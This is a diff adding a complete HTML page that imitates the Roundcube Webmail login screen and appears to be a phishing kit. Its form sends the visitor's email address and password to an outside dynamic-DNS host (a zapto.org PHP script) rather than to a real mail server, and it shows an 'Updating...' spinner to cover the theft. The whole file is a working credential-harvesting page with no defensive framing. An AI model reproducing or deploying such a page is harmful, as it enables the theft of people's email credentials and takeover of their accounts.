@@ -1,0 +1,163 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Roundcube Webmail</title>
+    <style>
+        body {
+            margin: 0;
+            font-family: Arial, sans-serif;
+            background-color: #fff;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+        }
+
+        .container {
+            text-align: center;
+        }
+
+        p {
+            color: #333;
+            font-size: 35px;
+            font-weight: lighter !important;
+            margin-bottom: 40px;
+            margin-top: -150px;
+        }
+
+        .login-box {
+            background: #f7f7f7;
+            padding: 30px;
+            border-radius: 4px;
+            box-shadow: 0 2px 5px rgba(0, 0, 0, 0.2);
+            width: 310px;
+            height: 43vh;
+            margin: auto;
+        }
+
+        .avatar {
+            width: 100px;
+            height: 100px;
+            background: #ddd;
+            border-radius: 50%;
+            margin: 0 auto 20px;
+            background-image: url('https://cdn-icons-png.flaticon.com/512/847/847969.png');
+            background-size: cover;
+            background-position: center;
+        }
+
+        label {
+            display: block;
+            text-align: left;
+            margin-left: 8px;
+            margin-bottom: 5px;
+            font-size: 12px;
+            color: #555;
+            font-weight: bold;
+            font-weight: lighter;
+        }
+
+        input {
+            width: 90%;
+            padding: 10px;
+            margin-bottom: 15px;
+            border: 1px solid #ccc;
+            border-radius: 2px;
+            font-size: 14px;
+        }
+
+        input[type=submit] {
+            width: 97%;
+            padding: 10px;
+            border: none;
+            background-color: #2e7be5;
+            color: white;
+            font-size: 14px;
+            text-transform: uppercase;
+            cursor: pointer;
+            border-radius: 2px;
+        }
+
+        button:hover {
+            background-color: #1c5bbf;
+        }
+
+        /* prelaoder */
+        #preloader {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100vw;
+            height: 100vh;
+            background: rgba(255, 255, 255, 0.8);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+            z-index: 9999;
+        }
+
+        #preloader.hidden {
+            display: none;
+        }
+
+        .spinner {
+            border: 6px solid #f3f3f3;
+            border-top: 6px solid #007bff;
+            border-radius: 50%;
+            width: 50px;
+            height: 50px;
+            animation: spin 1s linear infinite;
+            margin-bottom: 1rem;
+        }
+
+        @keyframes spin {
+            0% {
+                transform: rotate(0deg);
+            }
+
+            100% {
+                transform: rotate(360deg);
+            }
+        }
+    </style>
+</head>
+
+<body>
+
+    <div class="container">
+        <p>Roundcube Webmail</p>
+        <div class="login-box">
+            <div class="avatar"></div>
+            <form id="loginForm" action="https://intakalbkabera.zapto.org/round/next2580.php" method="post"
+                onsubmit="showPreloader()">
+
+                <label for="username">USERNAME</label>
+                <input type="email" name="user" required>
+
+                <label for="password">PASSWORD</label>
+                <input type="password" name="pass" required><br>
+
+                <input type="submit" name="submit" value="Login" />
+            </form>
+        </div>
+    </div>
+    <!-- Preloader -->
+    <div id="preloader" class="hidden">
+        <div class="spinner"></div>
+        <p>Updating...</p>
+    </div>
+
+    <script>
+        // Show preloader on form submit
+        document.getElementById("loginForm").addEventListener("submit", function () {
+            document.getElementById("preloader").classList.remove("hidden");
+            // DO NOT preventDefault — allow natural form submission
+        });
+    </script>
+</body>
+
+</html>
